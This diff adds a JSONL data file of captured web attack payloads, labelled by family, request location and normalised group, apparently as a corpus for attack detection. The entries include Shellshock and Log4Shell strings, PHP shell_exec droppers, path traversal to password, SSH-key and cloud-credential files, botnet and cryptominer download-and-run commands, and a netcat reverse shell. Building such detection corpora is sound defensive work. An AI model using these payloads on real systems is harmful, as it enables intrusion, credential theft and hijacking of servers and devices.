@@ -1,0 +1,249 @@
+{"value": "() { :;};/usr/bin/perl -e 'print \"Content-Type: text/plain\\r\\n\\r\\nZAZAZA\"';system(\"wget -O /tmp/gif.gif http://host43.example/gif.gif;curl -O /tmp/gif.gif http://host43.example/gif.gif; lwp-download -a http://host43.example/gif.gif /tmp/gif.gif;perl /tmp/gif.gif;rm -rf /tmp/gif.gif*;exit\")", "family": "code", "where": "header", "group": "code() { :;};/usr/bin/perl -e 'print \"conten"}
+{"value": "../../../../../../../../usr/local/lib/php/pearcmd", "family": "code", "where": "query", "group": "code../../../../../../../../usr/local/lib/ph"}
+{"value": "<?=shell_exec(base64_decode(\"Y3VybCAxNzYuNjUuMTQ5LjE5MyB8IHNo\"));die()?>", "family": "code", "where": "query", "group": "code<?=shell_exec(base0_decode(\"T\"));die()?>"}
+{"value": "<?=shell_exec(base64_decode(\"Y3VybCAxNzYuNjUuMTQ4LjcyIHwgc2g=\"));die()?>", "family": "code", "where": "query", "group": "code<?=shell_exec(base0_decode(\"T=\"));die()?"}
+{"value": "/<?echo(md5(\"hi\"));?> /tmp/index1.php", "family": "code", "where": "query", "group": "code<?echo(md0(\"hi\"));?> /tmp/index0.php"}
+{"value": "/index/\\\\think\\\\app/invokefunction", "family": "code", "where": "query", "group": "code\\\\think\\\\app/invokefunction"}
+{"value": "/Index/\\think\\app/invokefunction", "family": "code", "where": "query", "group": "code\\think\\app/invokefunction"}
+{"value": "/index/\\think\\app/invokefunction", "family": "code", "where": "query", "group": "code\\think\\app/invokefunction"}
+{"value": "%ADd allow_url_include%3D1 %ADd auto_prepend_file%3Dphp://input", "family": "code", "where": "query", "group": "code�d allow_url_include=0 �d auto_prepend_f"}
+{"value": "~${env:HOSTNAME}}", "family": "lookup", "where": "cookie", "group": "lookup${env:hostname}}"}
+{"value": "~${env:PWD}", "family": "lookup", "where": "cookie", "group": "lookup${env:pwd}"}
+{"value": "~${env:USERNAME}", "family": "lookup", "where": "cookie", "group": "lookup${env:username}"}
+{"value": "~${env:USER}", "family": "lookup", "where": "cookie", "group": "lookup${env:user}"}
+{"value": "~${java:runtime}", "family": "lookup", "where": "cookie", "group": "lookup${java:runtime}"}
+{"value": "${jndi:ldap://${hostName}.cookievalue.d65oqn97a5rsrk1jon50mpkjwy5ff7nau.oast.me}", "family": "lookup", "where": "cookie", "group": "lookup${jndi:ldap://${hostname}.cookievalue.T."}
+{"value": "${jndi:ldap://127.0.0.1", "family": "lookup", "where": "query", "group": "lookup${jndi:ldap://0.0.0.0"}
+{"value": "${jndi:ldap://127.0.0.1#.${hostName}.origin.d65oqn97a5rsrk1jon50t583pdj5ot4xq.oast.me}", "family": "lookup", "where": "header", "group": "lookup${jndi:ldap://0.0.0.0#.${hostname}.origi"}
+{"value": "${jndi:ldap://127.0.0.1#.${hostName}.referer.d65oqn97a5rsrk1jon50rmwoaj11mmhsr.oast.me}", "family": "lookup", "where": "header", "group": "lookup${jndi:ldap://0.0.0.0#.${hostname}.refer"}
+{"value": "${jndi:ldap://127.0.0.1#.${hostName}.useragent.d65oqn97a5rsrk1jon50nrnsoiw3mka71.oast.me}", "family": "lookup", "where": "header", "group": "lookup${jndi:ldap://0.0.0.0#.${hostname}.usera"}
+{"value": "${jndi:ldap://127.0.0.1#.${hostName}.xapiversion.d65oqn97a5rsrk1jon501i7nr1qw3wtw3.oast.me}", "family": "lookup", "where": "header", "group": "lookup${jndi:ldap://0.0.0.0#.${hostname}.xapiv"}
+{"value": "${jndi:ldap://127.0.0.1#.${hostName}.xdruidcomment.d65oqn97a5rsrk1jon50mbdbti9aww885.oast.me}", "family": "lookup", "where": "header", "group": "lookup${jndi:ldap://0.0.0.0#.${hostname}.xdrui"}
+{"value": "${jndi:ldap://127.0.0.1#.${hostName}.xforwardedfor.d65oqn97a5rsrk1jon50dis4yh5df6z55.oast.me}, 203.0.113.193", "family": "lookup", "where": "header", "group": "lookup${jndi:ldap://0.0.0.0#.${hostname}.xforw"}
+{"value": "${jndi:ldap://127.0.0.1#.${hostName}.xorigin.d65oqn97a5rsrk1jon50tka7omfwsnhk9.oast.me}", "family": "lookup", "where": "header", "group": "lookup${jndi:ldap://0.0.0.0#.${hostname}.xorig"}
+{"value": "${jndi:ldap://203.0.113.45:1389/LmVqX1AAAgCtQ_5oAAAAABAB4WQ/${java:os};~${java:version};~${java:runtime};~${java:locale};~${sys:java.class.path};~${sys:user.country};~${sys:user.timezone};~${env:USER};~${env:USERNAME};~${env:PWD};~${env:HOSTNAME}}", "family": "lookup", "where": "header", "group": "lookup${jndi:ldap://0.0.0.0:0/lmvqx0aaagctq_0o"}
+{"value": "${jndi:ldap://203.0.113.45:1389/LmVqX1AAAQCtQ_5oAAAAACgv4eM/${java:os};~${java:version};~${java:runtime};~${java:locale};~${sys:java.class.path};~${sys:user.country};~${sys:user.timezone};~${env:USER};~${env:USERNAME};~${env:PWD};~${env:HOSTNAME}}", "family": "lookup", "where": "header", "group": "lookup${jndi:ldap://0.0.0.0:0/lmvqx0aaaqctq_0o"}
+{"value": "${jndi:ldap://203.0.113.45:1389/LmVqX1AABACtQ_5oAAAAACFbkLE/${java:os}", "family": "lookup", "where": "cookie", "group": "lookup${jndi:ldap://0.0.0.0:0/lmvqx0aabactq_0o"}
+{"value": "${jndi:ldap://203.0.113.45:1389/LmVqX1AABgDwQgZpAAAAAL_X4-Q/${java:os};~${java:version};~${java:runtime};~${java:locale};~${sys:java.class.path};~${sys:user.country};~${sys:user.timezone};~${env:USER};~${env:USERNAME};~${env:PWD};~${env:HOSTNAME}}", "family": "lookup", "where": "header", "group": "lookup${jndi:ldap://0.0.0.0:0/lmvqx0aabgdwqgzp"}
+{"value": "~${sys:java.class.path}", "family": "lookup", "where": "cookie", "group": "lookup${sys:java.class.path}"}
+{"value": "~${sys:user.country}", "family": "lookup", "where": "cookie", "group": "lookup${sys:user.country}"}
+{"value": "~${sys:user.timezone}", "family": "lookup", "where": "cookie", "group": "lookup${sys:user.timezone}"}
+{"value": "t('${${env:NaN:-j}ndi${env:NaN:-:}${env:NaN:-l}dap${env:NaN:-:}//203.0.113.225:3306/TomcatBypass/Command/Base64/ZXhwb3J0IEhPTUU9L3RtcDsgY3VybCAtcyAtTCBodHRwOi8vNDYuOC4yMzEuMjI0L3NjcmlwdHMvNHRoZXBvb2xfbWluZXIuc2ggfCBiYXNoIC1zOyB3Z2V0IC1xTy0gaHR0cDovLzQ2LjguMjMxLjIyNC9zY3JpcHRzLzR0aGVwb29sX21pbmVyLnNoIHwgYmFzaCAtcw==}')", "family": "lookup", "where": "cookie", "group": "lookup('${${env:nan:-j}ndi${env:nan:-:}${env:n"}
+{"value": "t('${${env:NaN:-j}ndi${env:NaN:-:}${env:NaN:-l}dap${env:NaN:-:}//203.0.113.3:3306/TomcatBypass/Command/Base64/Y3VybCAtcyAtTCBodHRwczovL2Rvd25sb2FkLmMzcG9vbC5vcmcveG1yaWdfc2V0dXAvcmF3L21hc3Rlci9zZXR1cF9jM3Bvb2xfbWluZXIuc2ggfCBMQ19BTEw9ZW5fVVMuVVRGLTggYmFzaCAtcyA0ODZ4cXc3eXNYZEt3N1JrVnpUNXRkU2lEdEU2c294VWRZYUdhR0UxR29hQ2R2QkY3clZnNW9NWEw5cEZ4M3JCMVdVQ1pySnZkNkFITUZXaXBlWXQ1ZUZOVXg5cG1HTg==}')", "family": "lookup", "where": "cookie", "group": "lookup('${${env:nan:-j}ndi${env:nan:-:}${env:n"}
+{"value": "t('${${env:NaN:-j}ndi${env:NaN:-:}${env:NaN:-l}dap${env:NaN:-:}//203.0.113.3:3306/TomcatBypass/Command/Base64/Y3VybCAtcyAtTCBodHRwczovL2Rvd25sb2FkLmMzcG9vbC5vcmcveG1yaWdfc2V0dXAvcmF3L21hc3Rlci9zZXR1cF9jM3Bvb2xfbWluZXIuc2ggfCBMQ19BTEw9ZW5fVVMuVVRGLTggYmFzaCAtcyA0ODZ4cXc3eXNYZEt3N1JrVnpUNXRkU2lEdEU2c294VWRZYUdhR0UxR29hQ2R2QkY3clZnNW9NWEw5cEZ4M3JCMVdVQ1pySnZkNkFITUZXaXBlWXQ1ZUZOVXg5cG1HTg==}'), 203.0.113.84", "family": "lookup", "where": "header", "group": "lookup('${${env:nan:-j}ndi${env:nan:-:}${env:n"}
+{"value": "t('${${env:NaN:-j}ndi${env:NaN:-:}${env:NaN:-l}dap${env:NaN:-:}//203.0.113.82:3389/TomcatBypass/Command/Base64/ZXhwb3J0IEhPTUU9L3RtcDsgY3VybCAtcyAtTCBodHRwczovL2Rvd25sb2FkLmMzcG9vbC5vcmcveG1yaWdfc2V0dXAvcmF3L21hc3Rlci9zZXR1cF9jM3Bvb2xfbWluZXIuc2ggfCBMQ19BTEw9ZW5fVVMuVVRGLTggYmFzaCAtcyA0ODZ4cXc3eXNYZEt3N1JrVnpUNXRkU2lEdEU2c294VWRZYUdhR0UxR29hQ2R2QkY3clZnNW9NWEw5cEZ4M3JCMVdVQ1pySnZkNkFITUZXaXBlWXQ1ZUZOVXg5cG1HTg==}')", "family": "lookup", "where": "cookie", "group": "lookup('${${env:nan:-j}ndi${env:nan:-:}${env:n"}
+{"value": "../", "family": "path", "where": "query", "group": "path../"}
+{"value": "/%2e%2e%2f", "family": "path", "where": "path", "group": "path../"}
+{"value": "/javax.faces.resource.../", "family": "path", "where": "path", "group": "path../"}
+{"value": "/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f/etc/passwd", "family": "path", "where": "path", "group": "path../../../../../../../..//etc/passwd"}
+{"value": "../../../../../../../../tmp/index1", "family": "path", "where": "query", "group": "path../../../../../../../../tmp/index0"}
+{"value": "/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f/etc/passwd", "family": "path", "where": "path", "group": "path../../../../../../..//etc/passwd"}
+{"value": "/%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f%2e%2e%2f/etc/passwd", "family": "path", "where": "path", "group": "path../../../../../..//etc/passwd"}
+{"value": "../../../../../../boot.ini", "family": "path", "where": "query", "group": "path../../../../../../boot.ini"}
+{"value": "/..%2f..%2f..%2f..%2f..%2f..%2fetc/hostname", "family": "path", "where": "path", "group": "path../../../../../../etc/hostname"}
+{"value": "../../../../../../etc/passwd", "family": "path", "where": "query", "group": "path../../../../../../etc/passwd"}
+{"value": "/..%2f..%2f..%2f..%2f..%2f..%2fetc/php.ini", "family": "path", "where": "path", "group": "path../../../../../../etc/php.ini"}
+{"value": "/..%2f..%2f..%2f..%2f..%2f..%2fetc/shadow", "family": "path", "where": "path", "group": "path../../../../../../etc/shadow"}
+{"value": "/..%2f..%2f..%2f..%2f..%2f..%2fproc/self/environ", "family": "path", "where": "path", "group": "path../../../../../../proc/self/environ"}
+{"value": "/..%2f..%2f..%2f..%2f..%2f..%2froot/.bash_history", "family": "path", "where": "path", "group": "path../../../../../../root/.bash_history"}
+{"value": "./../../../../../../server/R0jdE9.jsp", "family": "path", "where": "query", "group": "path../../../../../../server/r0jde0.jsp"}
+{"value": "/..%2f..%2f..%2f..%2f..%2f..%2fvar/log/apache2/access.log", "family": "path", "where": "path", "group": "path../../../../../../var/log/apache0/access"}
+{"value": "/..%2f..%2f..%2f..%2f..%2f..%2fvar/log/nginx/access.log", "family": "path", "where": "path", "group": "path../../../../../../var/log/nginx/access.l"}
+{"value": "/..%2f..%2f..%2f..%2f..%2f..%2fwindows\\system32\\config\\SAM", "family": "path", "where": "path", "group": "path../../../../../../windows\\T\\config\\sam"}
+{"value": "/..%2f..%2f..%2f..%2f..%2f..%2fwindows\\win.ini", "family": "path", "where": "path", "group": "path../../../../../../windows\\win.ini"}
+{"value": "../../../../../../~/.aws/credentials", "family": "path", "where": "query", "group": "path../../../../../../~/.aws/credentials"}
+{"value": "/api/v2.0/cmdb/system/admin/../../../../../cgi-bin/fwbcgi", "family": "path", "where": "path", "group": "path../../../../../cgi-bin/fwbcgi"}
+{"value": "/@fs/..%2f..%2f..%2f..%2f..%2froot/.env", "family": "path", "where": "path", "group": "path../../../../../root/.env"}
+{"value": "../../../../.env", "family": "path", "where": "query", "group": "path../../../../.env"}
+{"value": "/../../../../////////////////////////bin/sslvpnd", "family": "path", "where": "query", "group": "path../../../../////////////////////////bin/"}
+{"value": "/../../../..//////////dev/cmdb/sslvpn_websession", "family": "path", "where": "query", "group": "path../../../..//////////dev/cmdb/sslvpn_web"}
+{"value": "../../../../API/system/users/search?pagesize=1", "family": "path", "where": "query", "group": "path../../../../api/system/users/search?page"}
+{"value": "../../../../etc/hostname", "family": "path", "where": "query", "group": "path../../../../etc/hostname"}
+{"value": "../../../../etc/hosts", "family": "path", "where": "query", "group": "path../../../../etc/hosts"}
+{"value": "../../../../etc/mysql/my.cnf", "family": "path", "where": "query", "group": "path../../../../etc/mysql/my.cnf"}
+{"value": "../../../../etc/nginx/nginx.conf", "family": "path", "where": "query", "group": "path../../../../etc/nginx/nginx.conf"}
+{"value": "../../../../etc/passwd", "family": "path", "where": "query", "group": "path../../../../etc/passwd"}
+{"value": "../../../../etc/php.ini", "family": "path", "where": "query", "group": "path../../../../etc/php.ini"}
+{"value": "../../../../etc/shadow", "family": "path", "where": "query", "group": "path../../../../etc/shadow"}
+{"value": "../../../../home/user/.ssh/id_rsa", "family": "path", "where": "query", "group": "path../../../../home/user/.ssh/id_rsa"}
+{"value": "../../../../proc/self/environ", "family": "path", "where": "query", "group": "path../../../../proc/self/environ"}
+{"value": "../../../../root/.bash_history", "family": "path", "where": "query", "group": "path../../../../root/.bash_history"}
+{"value": "../../../../var/log/apache2/access.log", "family": "path", "where": "query", "group": "path../../../../var/log/apache0/access.log"}
+{"value": "../../../../var/log/nginx/access.log", "family": "path", "where": "query", "group": "path../../../../var/log/nginx/access.log"}
+{"value": "../../../../WINDOWS/system32/config/SAM", "family": "path", "where": "query", "group": "path../../../../windows/T/config/sam"}
+{"value": "../../../../WINDOWS/win.ini", "family": "path", "where": "query", "group": "path../../../../windows/win.ini"}
+{"value": "../../../../wp-config.php", "family": "path", "where": "query", "group": "path../../../../wp-config.php"}
+{"value": "../../../etc/passwd", "family": "path", "where": "query", "group": "path../../../etc/passwd"}
+{"value": "../../../pterodactyl", "family": "path", "where": "query", "group": "path../../../pterodactyl"}
+{"value": "../..////data/./config//sys_vd_root%2Broot.conf.gz", "family": "path", "where": "query", "group": "path../..////data/./config//sys_vd_root root"}
+{"value": "../../config", "family": "path", "where": "query", "group": "path../../config"}
+{"value": "../../config/", "family": "path", "where": "query", "group": "path../../config/"}
+{"value": "/static/link/../../etc/passwd", "family": "path", "where": "path", "group": "path../../etc/passwd"}
+{"value": "/..././", "family": "path", "where": "path", "group": "path.././"}
+{"value": "/assets../.git/config", "family": "path", "where": "path", "group": "path../.git/config"}
+{"value": "/content../.git/config", "family": "path", "where": "path", "group": "path../.git/config"}
+{"value": "/images../.git/config", "family": "path", "where": "path", "group": "path../.git/config"}
+{"value": "/img../.git/config", "family": "path", "where": "path", "group": "path../.git/config"}
+{"value": "/js../.git/config", "family": "path", "where": "path", "group": "path../.git/config"}
+{"value": "....//....//....//etc/passwd", "family": "path", "where": "query", "group": "path..//....//....//etc/passwd"}
+{"value": "../appsettings.json", "family": "path", "where": "query", "group": "path../appsettings.json"}
+{"value": "/toolbox-resource/../serverconfig.xml", "family": "path", "where": "path", "group": "path../serverconfig.xml"}
+{"value": "../WEB-INF", "family": "path", "where": "query", "group": "path../web-inf"}
+{"value": "/javax.faces.resource.../WEB-INF/web.xml.jsf", "family": "path", "where": "path", "group": "path../web-inf/web.xml.jsf"}
+{"value": "//.//.//.//.//.//./etc/hosts", "family": "path", "where": "path", "group": "path//.//.//.//.//.//./etc/hosts"}
+{"value": "//.//.//.//.//.//./etc/passwd", "family": "path", "where": "path", "group": "path//.//.//.//.//.//./etc/passwd"}
+{"value": "//.//.//.//.//.//./etc/shadow", "family": "path", "where": "path", "group": "path//.//.//.//.//.//./etc/shadow"}
+{"value": "//.//.//.//.//.//./proc/self/environ", "family": "path", "where": "path", "group": "path//.//.//.//.//.//./proc/self/environ"}
+{"value": "/////////////etc/hosts", "family": "path", "where": "path", "group": "path/////////////etc/hosts"}
+{"value": "/////////////etc/passwd", "family": "path", "where": "path", "group": "path/////////////etc/passwd"}
+{"value": "/////////////etc/shadow", "family": "path", "where": "path", "group": "path/////////////etc/shadow"}
+{"value": "/////////////proc/self/environ", "family": "path", "where": "path", "group": "path/////////////proc/self/environ"}
+{"value": "///////etc/passwd", "family": "path", "where": "path", "group": "path///////etc/passwd"}
+{"value": "///////etc/shadow", "family": "path", "where": "path", "group": "path///////etc/shadow"}
+{"value": "///////proc/self/environ", "family": "path", "where": "path", "group": "path///////proc/self/environ"}
+{"value": "/@fs/C://windows/win.ini", "family": "path", "where": "path", "group": "path/@fs/c://windows/win.ini"}
+{"value": "/@fs/proc/self/environ", "family": "path", "where": "path", "group": "path/@fs/proc/self/environ"}
+{"value": "/etc/group", "family": "path", "where": "path", "group": "path/etc/group"}
+{"value": "/etc/hosts", "family": "path", "where": "path", "group": "path/etc/hosts"}
+{"value": "/etc/issue", "family": "path", "where": "query", "group": "path/etc/issue"}
+{"value": "/etc/passwd", "family": "path", "where": "query", "group": "path/etc/passwd"}
+{"value": "/etc/shadow", "family": "path", "where": "path", "group": "path/etc/shadow"}
+{"value": "/etc/shadow-", "family": "path", "where": "path", "group": "path/etc/shadow-"}
+{"value": "/file:///etc/passwd", "family": "path", "where": "path", "group": "path/file:///etc/passwd"}
+{"value": "/proc/self/cmdline", "family": "path", "where": "path", "group": "path/proc/self/cmdline"}
+{"value": "/proc/self/cwd/", "family": "path", "where": "path", "group": "path/proc/self/cwd/"}
+{"value": "/proc/self/cwd/index.php", "family": "path", "where": "path", "group": "path/proc/self/cwd/index.php"}
+{"value": "/proc/self/cwd/main.py", "family": "path", "where": "path", "group": "path/proc/self/cwd/main.py"}
+{"value": "/proc/self/fd/", "family": "path", "where": "path", "group": "path/proc/self/fd/"}
+{"value": "/proc/self/maps", "family": "path", "where": "path", "group": "path/proc/self/maps"}
+{"value": "/proc/self/root/", "family": "path", "where": "path", "group": "path/proc/self/root/"}
+{"value": "/proc/self/status", "family": "path", "where": "path", "group": "path/proc/self/status"}
+{"value": "/proc/version", "family": "path", "where": "path", "group": "path/proc/version"}
+{"value": "/text-base/etc/passwd", "family": "path", "where": "path", "group": "path/text-base/etc/passwd"}
+{"value": "/%c0%ae%c0%ae/etc/passwd", "family": "path", "where": "path", "group": "path/����/etc/passwd"}
+{"value": "/..;/", "family": "path", "where": "path", "group": "path;/"}
+{"value": "/..;/..;/sensitive.txt", "family": "path", "where": "path", "group": "path;/..;/sensitive.txt"}
+{"value": "/..;/env.dev.js", "family": "path", "where": "path", "group": "path;/env.dev.js"}
+{"value": "/..;/env.development.js", "family": "path", "where": "path", "group": "path;/env.development.js"}
+{"value": "/..;/env.js", "family": "path", "where": "path", "group": "path;/env.js"}
+{"value": "/..;/env.prod.js", "family": "path", "where": "path", "group": "path;/env.prod.js"}
+{"value": "/..;/env.production.js", "family": "path", "where": "path", "group": "path;/env.production.js"}
+{"value": "/..\\", "family": "path", "where": "path", "group": "path\\"}
+{"value": "/..%5c..%5c..%5c..%5c..%5c..%5cetc/hostname", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\etc/hostname"}
+{"value": "/..\\..\\..\\..\\..\\..\\etc/hostname", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\etc/hostname"}
+{"value": "/..%5c..%5c..%5c..%5c..%5c..%5cetc/hosts", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\etc/hosts"}
+{"value": "/..%5c..%5c..%5c..%5c..%5c..%5cetc/passwd", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\etc/passwd"}
+{"value": "/..\\..\\..\\..\\..\\..\\etc/passwd", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\etc/passwd"}
+{"value": "/..%5c..%5c..%5c..%5c..%5c..%5cetc/php.ini", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\etc/php.ini"}
+{"value": "/..\\..\\..\\..\\..\\..\\etc/php.ini", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\etc/php.ini"}
+{"value": "/..%5c..%5c..%5c..%5c..%5c..%5cetc/shadow", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\etc/shadow"}
+{"value": "/..\\..\\..\\..\\..\\..\\etc/shadow", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\etc/shadow"}
+{"value": "/..\\..\\..\\..\\..\\..\\etc\\passwd", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\etc\\passwd"}
+{"value": "/..%5c..%5c..%5c..%5c..%5c..%5cproc/self/environ", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\proc/self/environ"}
+{"value": "/..\\..\\..\\..\\..\\..\\proc/self/environ", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\proc/self/environ"}
+{"value": "/..%5c..%5c..%5c..%5c..%5c..%5croot/.bash_history", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\root/.bash_history"}
+{"value": "/..\\..\\..\\..\\..\\..\\root/.bash_history", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\root/.bash_history"}
+{"value": "/..%5c..%5c..%5c..%5c..%5c..%5cvar/log/apache2/access.log", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\var/log/apache0/access.l"}
+{"value": "/..\\..\\..\\..\\..\\..\\var/log/apache2/access.log", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\var/log/apache0/access.l"}
+{"value": "/..%5c..%5c..%5c..%5c..%5c..%5cvar/log/nginx/access.log", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\var/log/nginx/access.log"}
+{"value": "/..\\..\\..\\..\\..\\..\\var/log/nginx/access.log", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\var/log/nginx/access.log"}
+{"value": "/..%5c..%5c..%5c..%5c..%5c..%5cwindows\\system32\\config\\SAM", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\windows\\T\\config\\sam"}
+{"value": "/..\\..\\..\\..\\..\\..\\windows\\system32\\config\\SAM", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\windows\\T\\config\\sam"}
+{"value": "/..%5c..%5c..%5c..%5c..%5c..%5cwindows\\win.ini", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\windows\\win.ini"}
+{"value": "/..\\..\\..\\..\\..\\..\\windows\\win.ini", "family": "path", "where": "path", "group": "path\\..\\..\\..\\..\\..\\windows\\win.ini"}
+{"value": "/...\\.\\", "family": "path", "where": "path", "group": "path\\.\\"}
+{"value": "/..\\/", "family": "path", "where": "path", "group": "path\\/"}
+{"value": "..\\\\WEB-INF", "family": "path", "where": "query", "group": "path\\\\web-inf"}
+{"value": "/%c0%ae%c0%ae\\\\%c0%ae%c0%ae/etc/passwd", "family": "path", "where": "path", "group": "path\\\\����/etc/passwd"}
+{"value": "/..%c0%af..%c0%af..%c0%af..%c0%af..%c0%af..%c0%afwindows\\win.ini", "family": "path", "where": "path", "group": "path\\win.ini"}
+{"value": "/..%e0%80%af..%e0%80%af..%e0%80%af..%e0%80%af..%e0%80%af..%e0%80%afwindows\\win.ini", "family": "path", "where": "path", "group": "path\\win.ini"}
+{"value": "//.//.//.//.//.//./windows\\win.ini", "family": "path", "where": "path", "group": "path\\win.ini"}
+{"value": "/////////////windows\\win.ini", "family": "path", "where": "path", "group": "path\\win.ini"}
+{"value": "///////windows\\win.ini", "family": "path", "where": "path", "group": "path\\win.ini"}
+{"value": "file:///app/.env", "family": "path", "where": "query", "group": "pathfile:///app/.env"}
+{"value": "file:///proc/self/environ", "family": "path", "where": "query", "group": "pathfile:///proc/self/environ"}
+{"value": "file:///root/.env", "family": "path", "where": "query", "group": "pathfile:///root/.env"}
+{"value": "php://filter/convert.base64-encode/resource=wp-config.php", "family": "path", "where": "query", "group": "pathphp://filter/convert.base0-encode/resour"}
+{"value": "php://input", "family": "path", "where": "query", "group": "pathphp://input"}
+{"value": "php://temp", "family": "path", "where": "query", "group": "pathphp://temp"}
+{"value": "$(id>`cd /tmp%3B rm -rf r%3B wget http://203.0.113.227/r%3B chmod 777 r%3B ./r tplink%3B rm -rf r`)", "family": "shell", "where": "query", "group": "shell$(id>`cd /tmp; rm -rf r; wget http://0.0"}
+{"value": "$(id>`cd /tmp%3B rm -rf r%3B wget http://203.0.113.8/r%3B chmod 777 r%3B ./r tplink%3B rm -rf r`)", "family": "shell", "where": "query", "group": "shell$(id>`cd /tmp; rm -rf r; wget http://0.0"}
+{"value": "$(id>`cd /tmp%3B rm -rf sh%3B wget http://203.0.113.227/sh%3B chmod 777 sh%3B ./sh tplink%3B rm -rf sh`)", "family": "shell", "where": "query", "group": "shell$(id>`cd /tmp; rm -rf sh; wget http://0."}
+{"value": "$(wget http://203.0.113.136/x/tplink -O-|sh)", "family": "shell", "where": "query", "group": "shell$(wget http://0.0.0.0/x/tplink -o-|sh)"}
+{"value": "$(wget http://203.0.113.223/x/tplink -O-|sh)", "family": "shell", "where": "query", "group": "shell$(wget http://0.0.0.0/x/tplink -o-|sh)"}
+{"value": "1%26$(id| base64);", "family": "shell", "where": "query", "group": "shell&$(id| base0);"}
+{"value": "'%3Bcd /tmp%3B wget -q -O binary.sh http://203.0.113.109/shadow/bins/binary.sh%3B busybox wget -q -O binary.sh http://203.0.113.109/shadow/bins/binary.sh%3B curl -fsSL -o binary.sh http://203.0.113.109/shadow/bins/binary.sh%3B sh binary.sh%3B'", "family": "shell", "where": "query", "group": "shell';cd /tmp; wget -q -o binary.sh http://0"}
+{"value": "'%3Bwget http://203.0.113.144/shadow.sh -O /tmp/s%3B sh /tmp/s%3B'", "family": "shell", "where": "query", "group": "shell';wget http://0.0.0.0/shadow.sh -o /tmp/"}
+{"value": "'%3Bwget http://203.0.113.109/shadow/bins/binary.sh -O /tmp/binary.sh%3B chmod 777 /tmp/binary.sh%3B sh /tmp/binary.sh%3B'", "family": "shell", "where": "query", "group": "shell';wget http://0.0.0.0/shadow/bins/binary"}
+{"value": "/bin/sh", "family": "shell", "where": "path", "group": "shell/bin/sh"}
+{"value": "/root:x:0:0:root:/root:/bin/bash", "family": "shell", "where": "path", "group": "shell/root:x:0:0:root:/root:/bin/bash"}
+{"value": "mkfifo /tmp/f%3B /bin/sh -i < /tmp/f 2>%261 | nc 203.0.113.67 6667 > /tmp/f", "family": "shell", "where": "query", "group": "shell; /bin/sh -i < /tmp/f 0>&0 | nc 0.0.0.0 "}
+{"value": "wget http://203.0.113.109/shadow/bins/binary.sh -O /tmp/binary.sh%3B chmod 777 /tmp/binary.sh%3B sh /tmp/binary.sh", "family": "shell", "where": "query", "group": "shell; chmod 0 /tmp/binary.sh; sh /tmp/binary"}
+{"value": "for pid in /proc/[0-9]*%3B do case $(ls -l $pid/exe) in *'(deleted)'*|*'/.'*) kill -9 ${pid##*/} %3B%3B esac%3B done%3B while read -r line%3B do case $line in *\"/proc/\"*) pid%3D${line##*/proc/}%3B kill -9 ${pid%% *}%3B %3B%3B esac%3B done < /proc/mounts%3Bcd /tmp%3Brm arm7.urbotnetisass%3B wget http://203.0.113.155/arm7.urbotnetisass%3B chmod 777 *%3B ./arm7.urbotnetisass tbk", "family": "shell", "where": "query", "group": "shell; do case $(ls -l $pid/exe) in *'(delete"}
+{"value": "cd /tmp%3B rm arm7%3B rm payload.sh%3B wget http://203.0.113.104/payload.sh -O- | sh", "family": "shell", "where": "query", "group": "shell; rm arm0; rm payload.sh; wget http://0."}
+{"value": "wget http://203.0.113.144/shadow.sh -O /tmp/s%3B sh /tmp/s", "family": "shell", "where": "query", "group": "shell; sh /tmp/s"}
+{"value": "cd /tmp%3B wget -q -O binary.sh http://203.0.113.109/shadow/bins/binary.sh%3B busybox wget -q -O binary.sh http://203.0.113.109/shadow/bins/binary.sh%3B curl -fsSL -o binary.sh http://203.0.113.109/shadow/bins/binary.sh%3B sh binary.sh", "family": "shell", "where": "query", "group": "shell; wget -q -o binary.sh http://0.0.0.0/sh"}
+{"value": "cd%20%2Ftmp%3B%20wget%20http%3A%2F%2F203.0.113.6%2Fshk%3B%20chmod%20777%20shk%3B%20.%2Fshk%20twix.tplink%3B%0A)", "family": "shell", "where": "query", "group": "shell; wget http://0.0.0.0/shk; chmod 0 shk; "}
+{"value": "cd /tmp%3B wget http://203.0.113.23/tbk.sh%3B chmod 777 tbk.sh%3B sh tbk.sh%3B tftp 203.0.113.23 -c get tbk1.sh%3B chmod 777 tbk1.sh%3B sh tbk1.sh%3B tftp -r tbk2.sh -g 203.0.113.23%3B chmod 777 tbk2.sh%3B sh tbk2.sh%3B ftpget -v -u anonymous -p anonymous -P 21 203.0.113.23 tbk1.sh tbk1.sh%3B sh tbk1.sh%3B rm -rf tbk.sh tbk1.sh tbk2.sh tbk1.sh", "family": "shell", "where": "query", "group": "shell; wget http://0.0.0.0/tbk.sh; chmod 0 tb"}
+{"value": "cd /tmp%3B wget http://203.0.113.21:36695/cat.sh -O- | sh%3B curl -O http://203.0.113.21:36695/cat.sh%3B chmod 777 cat.sh%3B sh cat.sh", "family": "shell", "where": "query", "group": "shell; wget http://0.0.0.0:0/cat.sh -o- | sh;"}
+{"value": "/admin;/actuator/env", "family": "shell", "where": "path", "group": "shell;/actuator/env"}
